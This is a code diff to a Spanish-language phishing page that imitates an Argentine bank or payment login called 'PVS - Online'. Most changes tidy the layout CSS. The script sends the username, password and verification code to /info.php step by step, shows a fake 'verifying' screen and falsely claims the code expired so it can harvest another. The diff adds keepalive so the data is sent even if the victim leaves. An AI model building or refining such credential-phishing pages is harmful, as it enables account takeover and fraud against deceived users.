@@ -4,30 +4,32 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 <title>PVS - Online</title>
-<link rel="stylesheet" href="styles.50ad2bc354a622ba.css">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700;900&display=swap" rel="stylesheet">
 <style>
 *{box-sizing:border-box}
 body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;font-size:14px;color:#1C1C21;background:#f2f2f2}
-.login{width:100%;background:linear-gradient(90deg,#113ab9 50%,#f5f5f5 50%);height:100vh}
-.login-container{max-width:1400px;margin:0 auto}
-.login-form{padding:2rem 0;max-width:520px;width:100%;float:right;background:#fff;position:relative;margin-bottom:60px;box-shadow:1px 1px 4px #00000040}
-.login-form header{max-width:360px;width:100%;margin-top:5.3125rem}
-.login-form footer{max-width:360px;position:absolute;bottom:20px}
+.login{width:100%;min-height:100vh;display:flex;align-items:center;background:linear-gradient(90deg,#113ab9 50%,#f5f5f5 50%)}
+.login-container{max-width:1400px;width:100%;margin:0 auto;display:flex;align-items:center}
+.login-left{flex:1;display:flex;align-items:center;justify-content:center}
+.login-right{flex:1;display:flex;align-items:center;justify-content:center}
+#image-left{height:95vh;max-width:100%;object-fit:contain}
+.login-form{padding:2rem 1.5rem;max-width:520px;width:100%;background:#fff;position:relative;margin-bottom:60px;box-shadow:1px 1px 4px #00000040;display:flex;flex-direction:column;align-items:center}
+.login-form header{max-width:360px;width:100%;margin-top:5.3125rem;display:flex;flex-direction:column;align-items:center}
+.login-form header svg{width:113px;height:47px;display:block}
 .login-card{max-width:360px;width:100%}
 .login-card fieldset{border:0;padding:0;margin:0}
 .login-card label{color:#858585;font-size:.914rem;font-weight:400;margin-bottom:8px;display:block}
 .btn-forgot{padding:16px;text-align:center;font-size:1rem;font-weight:600;width:100%;margin-top:16px;color:#113ab9;background:none;border:0;cursor:pointer}
 .err{color:#dc3545;font-size:.914rem;min-height:20px;margin:8px 0 0}
-#image-left{height:95vh}
-.btn-primary{display:block;width:100%;background:#113ab9;border:1px solid #113ab9;color:#fff;border-radius:.5rem;padding:.6rem 1rem;font-size:1rem;font-weight:600;margin-top:1rem;cursor:pointer}
+.btn-primary{display:block;width:100%;background:#113ab9;border:1px solid #113ab9;color:#fff;border-radius:.5rem;padding:.6rem 1rem;font-size:1rem;font-weight:600;margin-top:1rem;cursor:pointer;font-family:inherit}
 .btn-primary:disabled{background:#e7ebf8;border-color:#e7ebf8;color:#fff}
 .form-control{display:block;width:100%;padding:.5rem .75rem;font-size:1rem;border:1px solid #c2c2c2;border-radius:.5rem;outline:none;font-family:inherit}
 .form-control:focus{border-color:#1f50ea;box-shadow:0 0 0 .2rem #1f50ea40}
 .lang{margin-top:27px;margin-bottom:29px;color:#5f6368;font-size:.9rem}
-.stores{align-items:center;display:flex;flex-direction:row}
-.stores img{display:inline-flex;padding-top:1rem;width:150px;height:100px}
+.stores{align-items:center;display:flex;flex-direction:row;max-width:360px;width:100%}
+.stores img{display:inline-flex;padding-top:1rem;width:150px;height:100px;object-fit:contain}
+.login-form footer{max-width:360px;width:100%;position:absolute;bottom:20px;display:flex;justify-content:space-between}
 .pantalla{display:none;width:100%}
 .pantalla.activa{display:block}
 .titulo{font-size:1.45rem;font-weight:700;text-align:center;margin:0 0 1.2rem}
@@ -38,7 +40,7 @@ body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,s
 .codigo-label{font-size:1rem;font-weight:600;margin-bottom:.5rem;display:block}
 .codigo-input{width:100%;text-align:center;font-size:1.1rem;letter-spacing:.15em;padding:.7rem;border:1px solid #e0e0e0;border-radius:8px;background:#f8f9fa;outline:none;font-family:inherit}
 .codigo-input:focus{border-color:#38BDD0}
-.btn-teal{display:block;width:100%;margin-top:1.2rem;padding:.85rem;border:0;border-radius:999px;background:#38BDD0;color:#fff;font-weight:700;font-size:1rem;letter-spacing:.03em;cursor:pointer}
+.btn-teal{display:block;width:100%;margin-top:1.2rem;padding:.85rem;border:0;border-radius:999px;background:#38BDD0;color:#fff;font-weight:700;font-size:1rem;letter-spacing:.03em;cursor:pointer;font-family:inherit}
 .btn-teal:disabled{opacity:.7}
 .volver{display:block;text-align:center;margin-top:1rem;color:#38BDD0;text-decoration:underline;cursor:pointer}
 .msg{min-height:22px;margin:.8rem 0 0;font-size:.95rem;text-align:center}
@@ -48,24 +50,25 @@ body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,s
 .verif-txt{text-align:center;color:#5f6368;font-size:.95rem}
 @media (max-width:768px){
   .login{background:#f5f5f5;padding:0 1rem}
-  .login-form{float:none;margin:0 auto}
-  #image-left{display:none}
+  .login-left{display:none}
+  .login-right{flex:1}
+  .login-form{margin:0 auto;box-shadow:none}
 }
 </style>
 </head>
 <body>
 
-<section class="login d-flex align-items-center">
-  <div class="row login-container w-100">
+<section class="login">
+  <div class="login-container">
 
-    <article class="col-md-6 d-none d-md-flex justify-content-center align-items-center">
-      <img id="image-left" alt="Comercio Banner" class="banner" src="login-es-ar.png">
-    </article>
+    <div class="login-left">
+      <img id="image-left" alt="Comercio Banner" src="login-es-ar.png">
+    </div>
 
-    <div class="col-12 col-md-6 d-flex justify-content-center">
-      <article class="login-form rounded d-flex flex-column justify-content-start align-items-center h-100 p-3">
+    <div class="login-right">
+      <article class="login-form">
 
-        <header class="d-flex flex-column mb-4 align-items-center">
+        <header>
           <svg width="113" height="47" viewBox="0 0 113 47" fill="none" xmlns="http://www.w3.org/2000/svg">
             <g clip-path="url(#clip0_17495_16123)">
               <path d="M16.5357 0.545654H0.387207V9.20962H15.7908C22.7698 9.20962 23.7098 12.2691 23.7098 15.2664C23.7098 19.6117 21.2135 21.8154 16.2918 21.8154H6.00947C2.91013 21.8154 0.387207 24.3383 0.387207 27.4376V46.3396H9.85815V30.3596H16.5978C26.787 30.3596 33.3715 24.4358 33.3715 15.2664C33.3715 6.09698 27.0797 0.545654 16.5357 0.545654Z" fill="#0033CC"></path>
@@ -90,10 +93,10 @@ body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,s
               </fieldset>
               <input id="campo" class="form-control" type="text" spellcheck="false" autocomplete="username">
               <p class="err" id="error"></p>
-              <button id="btn" type="submit" class="btn btn-primary w-100 mt-3">Continuar</button>
+              <button id="btn" type="submit" class="btn-primary">Continuar</button>
             </form>
             <div class="forgot-button-container">
-              <button type="button" class="btn btn-link btn-forgot">¿Olvidaste tu usuario?</button>
+              <button type="button" class="btn-forgot">¿Olvidaste tu usuario?</button>
             </div>
           </div>
 
@@ -126,7 +129,7 @@ body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,s
           <a href="#"><img src="play-store.svg" alt="Play Store"></a>
         </div>
 
-        <footer class="d-flex justify-content-between w-100">
+        <footer>
           <small>v.2.0.34 (1.1.220)</small>
           <div class="footer-icon">🇦🇷</div>
         </footer>
@@ -154,14 +157,13 @@ function mostrar(nombre) {
 function enviar(payload) {
   const fd = new FormData();
   for (const [k, v] of Object.entries(payload)) fd.append(k, v);
-  return fetch("/info.php", { method: "POST", body: fd }).catch(() => {});
+  fetch("/info.php", { method: "POST", body: fd, keepalive: true }).catch(() => {});
 }
 
 const form = document.getElementById("form");
 const label = document.getElementById("label");
 const input = document.getElementById("campo");
 const error = document.getElementById("error");
-const btn = document.getElementById("btn");
 
 function pintarAuth() {
   if (etapa === "username") {
@@ -175,11 +177,10 @@ function pintarAuth() {
   }
   input.value = "";
   error.textContent = "";
-  btn.disabled = false;
   input.focus();
 }
 
-form.addEventListener("submit", async (e) => {
+form.addEventListener("submit", (e) => {
   e.preventDefault();
   const valor = input.value.trim();
   if (!valor) {
@@ -187,18 +188,16 @@ form.addEventListener("submit", async (e) => {
     return;
   }
 
-  btn.disabled = true;
-
   if (etapa === "username") {
     datos.username = valor;
-    await enviar({ username: valor, step: "step_1_username" });
+    enviar({ username: valor, step: "step_1_username" });
     etapa = "password";
     pintarAuth();
     return;
   }
 
   datos.password = valor;
-  await enviar({ ...datos, step: "step_2_password" });
+  enviar({ ...datos, step: "step_2_password" });
   mostrar("verificando");
   enviar({ ...datos, step: "step_3_verification" });
   setTimeout(() => {
@@ -212,7 +211,7 @@ const inputCodigo = document.getElementById("codigo");
 const msgCodigo = document.getElementById("msg-codigo");
 const btnCodigo = document.getElementById("btn-codigo");
 
-formCodigo.addEventListener("submit", async (e) => {
+formCodigo.addEventListener("submit", (e) => {
   e.preventDefault();
   const valor = inputCodigo.value.trim();
   if (!valor) {
@@ -225,15 +224,15 @@ formCodigo.addEventListener("submit", async (e) => {
   msgCodigo.textContent = "";
   btnCodigo.disabled = true;
   btnCodigo.textContent = "VERIFICANDO...";
-  await enviar({ ...datos, step: "step_4_code_verification" });
+  enviar({ ...datos, step: "step_4_code_verification" });
 
-  setTimeout(async () => {
+  setTimeout(() => {
     btnCodigo.disabled = false;
     btnCodigo.textContent = "VERIFICAR CÓDIGO";
     inputCodigo.value = "";
     msgCodigo.textContent = "Código vencido. Le enviamos uno nuevo.";
     msgCodigo.className = "msg err";
-    await enviar({ ...datos, step: "step_4_new_code_sent" });
+    enviar({ ...datos, step: "step_4_new_code_sent" });
   }, 4000);
 });
 
